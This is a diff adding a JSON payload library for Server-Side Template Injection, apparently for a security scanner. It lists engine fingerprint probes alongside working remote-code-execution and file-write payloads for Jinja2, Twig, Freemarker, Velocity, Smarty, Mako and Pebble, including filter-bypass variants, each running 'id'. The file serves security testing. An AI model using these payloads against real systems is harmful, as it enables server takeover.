@@ -1,0 +1,272 @@
+{
+  "schema_version": 2,
+  "category": "ssti",
+  "name": "Server-Side Template Injection",
+  "payloads": [
+    {
+      "id": "ssti_math_7x7",
+      "payload": "{{7*7}}",
+      "engines": ["jinja2", "twig", "nunjucks", "pebble", "handlebars"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["baseline", "arithmetic"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "Universal arithmetic probe"
+    },
+    {
+      "id": "ssti_math_dollar",
+      "payload": "${7*7}",
+      "engines": ["freemarker", "mako", "jsp-el", "groovy"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["baseline", "arithmetic"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "Dollar-style arithmetic probe"
+    },
+    {
+      "id": "ssti_math_hash",
+      "payload": "#{7*7}",
+      "engines": ["ruby-slim", "jsp-el"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["baseline", "arithmetic"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "Hash-style arithmetic probe"
+    },
+    {
+      "id": "ssti_math_erb",
+      "payload": "<%= 7*7 %>",
+      "engines": ["erb", "ejs"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["baseline", "arithmetic"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "ERB/EJS arithmetic probe"
+    },
+    {
+      "id": "ssti_math_razor",
+      "payload": "@(7*7)",
+      "engines": ["razor"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["baseline", "arithmetic"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "Razor arithmetic probe"
+    },
+    {
+      "id": "ssti_math_smarty",
+      "payload": "{math equation=\"7*7\"}",
+      "engines": ["smarty"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["baseline", "arithmetic"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "Smarty math tag"
+    },
+    {
+      "id": "ssti_math_velocity",
+      "payload": "#set($x=7*7)$x",
+      "engines": ["velocity"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["baseline", "arithmetic"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "Velocity set + print"
+    },
+    {
+      "id": "ssti_probe_multiply_string",
+      "payload": "{{7*'7'}}",
+      "engines": ["jinja2", "twig"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["engine-fingerprint"],
+      "oracle": {"type": "marker_reflection", "markers": ["7777777", "49"]},
+      "name": "Engine fingerprint: 7777777 = Twig, 49 = Jinja2",
+      "description": "Distinguishes Jinja2 from Twig without executing anything dangerous."
+    },
+    {
+      "id": "ssti_jinja_config",
+      "payload": "{{config}}",
+      "engines": ["jinja2"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["fingerprint", "flask"],
+      "oracle": {"type": "regex", "pattern": "SECRET_KEY|DEBUG|Config"},
+      "name": "Flask config disclosure"
+    },
+    {
+      "id": "ssti_jinja_rce_globals",
+      "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+      "engines": ["jinja2"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Jinja2 RCE via config globals"
+    },
+    {
+      "id": "ssti_jinja_rce_mro",
+      "payload": "{{''.__class__.__mro__[1].__subclasses__()[408]('id',shell=True,stdout=-1).communicate()[0]}}",
+      "engines": ["jinja2"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce", "subclass-index"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Jinja2 RCE via subclass walk",
+      "description": "The subclass index is Python-version dependent; the engine sweeps nearby indices."
+    },
+    {
+      "id": "ssti_jinja_rce_lipsum",
+      "payload": "{{ lipsum.__globals__['os'].popen('id').read() }}",
+      "engines": ["jinja2"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce", "no-dunder"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Jinja2 RCE via lipsum globals (no __class__ chain)",
+      "bypass_techniques": ["dunder_filter"]
+    },
+    {
+      "id": "ssti_jinja_rce_cycler",
+      "payload": "{{ cycler.__init__.__globals__.os.popen('id').read() }}",
+      "engines": ["jinja2"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce", "no-dunder"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Jinja2 RCE via cycler (no underscore attributes)",
+      "bypass_techniques": ["dunder_filter"]
+    },
+    {
+      "id": "ssti_jinja_attr_bracket",
+      "payload": "{{''['__class__']['__mro__'][1]['__subclasses__']()}}",
+      "engines": ["jinja2"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["bypass", "no-dot-attribute"],
+      "oracle": {"type": "regex", "pattern": "<class"},
+      "name": "Jinja2 attribute access via brackets",
+      "bypass_techniques": ["attribute_bracket"]
+    },
+    {
+      "id": "ssti_twig_rce_filter",
+      "payload": "{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}",
+      "engines": ["twig"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Twig RCE via filter callback"
+    },
+    {
+      "id": "ssti_twig_rce_map",
+      "payload": "{{['id']|map('system')|join}}",
+      "engines": ["twig"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce", "twig-2"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Twig map('system') RCE"
+    },
+    {
+      "id": "ssti_twig_sort_rce",
+      "payload": "{{['id']|sort('system')}}",
+      "engines": ["twig"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce", "twig-3"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Twig sort callback RCE (Twig 3)"
+    },
+    {
+      "id": "ssti_freemarker_execute",
+      "payload": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+      "engines": ["freemarker"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Freemarker Execute utility RCE"
+    },
+    {
+      "id": "ssti_freemarker_jython",
+      "payload": "<#assign ex=\"freemarker.template.utility.JythonRuntime\"?new()>${ex(\"import os; print(os.popen('id').read())\")}",
+      "engines": ["freemarker"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce", "jython"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Freemarker JythonRuntime RCE (Jython present)"
+    },
+    {
+      "id": "ssti_velocity_rce",
+      "payload": "#set($rt=$class.forName(\"java.lang.Runtime\"))#set($r=$rt.getRuntime())$r.exec(\"id\")",
+      "engines": ["velocity"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce"],
+      "oracle": {"type": "manual"},
+      "name": "Velocity Runtime.exec (no stdout by default)"
+    },
+    {
+      "id": "ssti_smarty_rce",
+      "payload": "{php}echo shell_exec('id');{/php}",
+      "engines": ["smarty"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Smarty {php} tag RCE (Smarty 3)"
+    },
+    {
+      "id": "ssti_smarty_iframe",
+      "payload": "{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,\"<?php echo 'sentinel'; ?>\",self::clearConfig())}",
+      "engines": ["smarty"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["file-write", "smarty-4"],
+      "oracle": {"type": "manual"},
+      "name": "Smarty 4 static method call"
+    },
+    {
+      "id": "ssti_mako_rce",
+      "payload": "${self.module.cache.util.os.popen('id').read()}",
+      "engines": ["mako"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Mako RCE via module cache"
+    },
+    {
+      "id": "ssti_handlebars_proto",
+      "payload": "{{#with \"s\" as |string|}}{{#with \"e\"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub \"constructor\")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push (lookup conslist \"constructor\")}}{{this.pop}}{{#each codelist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}",
+      "engines": ["handlebars"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["prototype-access", "handlebars-4"],
+      "oracle": {"type": "manual"},
+      "name": "Handlebars 4 prototype access gadget"
+    },
+    {
+      "id": "ssti_pebble_rce",
+      "payload": "{% set cmd = 'id' %}{{ cmd|exec }}",
+      "engines": ["pebble"],
+      "contexts": ["plain"],
+      "severity": "critical",
+      "tags": ["rce", "extension-dependent"],
+      "oracle": {"type": "regex", "pattern": "uid=\\d+"},
+      "name": "Pebble exec filter (extension dependent)"
+    },
+    {
+      "id": "ssti_jade_pug",
+      "payload": "#{7*7}",
+      "engines": ["pug", "jade"],
+      "contexts": ["plain"],
+      "severity": "high",
+      "tags": ["nodejs"],
+      "oracle": {"type": "marker_reflection", "markers": ["49"]},
+      "name": "Pug/Jade interpolation"
+    }
+  ]
+}
